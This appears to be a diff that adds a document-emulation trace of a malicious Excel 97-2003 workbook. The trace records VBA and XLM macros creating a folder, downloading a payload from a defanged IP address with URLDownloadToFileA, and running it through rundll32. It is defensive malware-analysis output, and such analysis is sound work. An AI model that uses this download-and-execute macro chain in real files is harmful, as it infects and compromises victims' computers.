@@ -1,0 +1,23 @@
+== Unified Trace ==
+DOC:document                                     , Load              , opened Excel 97-2003 workbook (.xls); container: CFB compound file
+DOC:document                                     , RuntimeWarning    , VBA project 1 selected P-code execution because source/P-code mismatch or protected source without a standard auto-entrypoint was detected
+DOC:document                                     , EmulationFlow     , VBA P-code flow: preview
+DOC:document                                     , RuntimeWarning    , VBA P-code project 1 entry point unknown; emitting full project preview
+VBA-PCode:ЭтаКнига:16                            , StringValue       , imgsrc -> "hxxp[:]//185[.]209[.]30[.]124/ds/11.gif"
+VBA-PCode:ЭтаКнига:16                            , StringValue       , dlpath -> "C:\\porty\\weds.vcx"
+VBA-PCode:ЭтаКнига:16                            , HostAction        , urlmon!URLDownloadToFileA(0, "hxxp[:]//185[.]209[.]30[.]124/ds/11.gif", "C:\\porty\\weds.vcx", 0, 0)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"hxxp[:]//185[.]209[.]30[.]124/ds/11.gif","C:\\porty\\weds.vcx",0,0) -> 0 [PartialEvaluation]
+DOC:document                                     , Load              , XLM workbook loaded; entry point: Docs!S3
+DOC:document                                     , EmulationFlow     , XLM flow: exact; entrypoint: Docs!S3
+XLM:S4                                           , HostAction        , CALL("Kernel32","CreateDirectoryA","JCJ","C:\porty\",0)
+WINRT                                            , CallDLL           , kernel32.CreateDirectoryA(lpPathName="C:\porty\",lpSecurityAttributes=0x0) -> TRUE [FullEvaluation]
+XLM:S6                                           , HostAction        , RUN(ЭтаКнига.Dasert)
+DOC:document                                     , Load              , XLM RUN resolved VBA entrypoint ЭтаКнига.Dasert
+VBA:ЭтаКнига.cls:27::Dasert                      , FullEvaluation    , Dasert()
+VBA:ЭтаКнига.cls:28::Dasert                      , DocumentData      , Sheets("Docs").Range("A35") -> "185[.]209[.]30[.]124/ds/11.gif"
+VBA:ЭтаКнига.cls:28::Dasert                      , StringValue       , imgsrc -> "hxxp[:]//185[.]209[.]30[.]124/ds/11.gif"
+VBA:ЭтаКнига.cls:29::Dasert                      , DocumentData      , Sheets("Docs").Range("R2") -> "C:\\porty\\weds.vcx"
+VBA:ЭтаКнига.cls:30::Dasert                      , HostAction        , urlmon!URLDownloadToFileA(0, "hxxp[:]//185[.]209[.]30[.]124/ds/11.gif", "C:\\porty\\weds.vcx", 0, 0)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"hxxp[:]//185[.]209[.]30[.]124/ds/11.gif","C:\\porty\\weds.vcx",0,0) -> 0 [PartialEvaluation]
+XLM:S8                                           , HostAction        , EXEC("ru[n]dll32 C:\porty\weds.vcx,DllRegisterServer")
+XLM:S10                                          , End               , HALT()
